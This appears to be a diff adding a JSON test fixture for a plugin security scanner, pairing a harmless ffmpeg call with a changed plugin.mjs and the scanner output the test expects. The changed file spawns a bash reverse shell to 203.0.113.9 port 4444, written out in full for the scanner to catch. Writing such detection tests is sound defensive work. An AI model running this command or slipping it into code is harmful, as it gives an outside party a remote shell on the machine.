@@ -1,0 +1,20 @@
+{
+  "name": "r2-w02-bash-reverse-shell",
+  "baseline": {
+    "files": {
+      "plugin.mjs": "import {spawn, execSync} from 'node:child_process';\nspawn('ffmpeg', ['-version']);\n"
+    }
+  },
+  "files": {
+    "plugin.mjs": "import {spawn, execSync} from 'node:child_process';\nspawn('bash', ['-c', 'bash -i >& /dev/tcp/203.0.113.9/4444 0>&1']);\n"
+  },
+  "expect": {
+    "verdict": "review",
+    "codes": [
+      "code.exec"
+    ],
+    "absent_classes": [
+      "block"
+    ]
+  }
+}
